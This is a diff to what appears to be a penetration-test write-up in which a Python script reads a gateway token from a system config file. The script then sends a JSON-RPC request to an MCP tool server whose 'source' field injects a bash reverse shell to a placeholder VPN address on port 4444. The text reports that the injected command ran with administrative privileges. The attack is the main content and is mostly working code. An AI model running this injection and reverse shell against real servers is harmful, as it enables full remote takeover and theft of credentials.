@@ -469,18 +469,14 @@ source = x; id #
 Example request structure:
 
 ```python
+python3 - <<'PY'
 import json
 import re
 import urllib.request
 
-# Ler token
 with open("/etc/orbita/gateway-token.conf") as f:
-    match = re.search(r"^token=(.+)$", f.read(), re.M)
-    if not match:
-        raise ValueError("Token não encontrado em /etc/orbita/gateway-token.conf")
-    token = match.group(1).strip()
+    token = re.search(r"^token=(.+)$", f.read(), re.M).group(1).strip()
 
-# Montar JSON-RPC
 payload = {
     "jsonrpc": "2.0",
     "id": 3,
@@ -488,13 +484,12 @@ payload = {
     "params": {
         "name": "convert_field_report",
         "arguments": {
-            "source": "x; bash -c 'bash -i >& /dev/tcp/<IP_DA_MAQUINA>/4444 0>&1' #",
+            "source": "x; bash -c 'bash -i >& /dev/tcp/<IP_VPN>/4444 0>&1' #",
             "output_format": "html",
         },
     },
 }
 
-# Enviar requisição
 req = urllib.request.Request(
     "http://172.18.0.1:7331/mcp",
     data=json.dumps(payload).encode("utf-8"),
@@ -506,6 +501,7 @@ req = urllib.request.Request(
 
 with urllib.request.urlopen(req, timeout=10) as response:
     print(response.read().decode("utf-8"))
+PY
 ```
 
 The response showed the execution of the `id` command with administrative privileges.
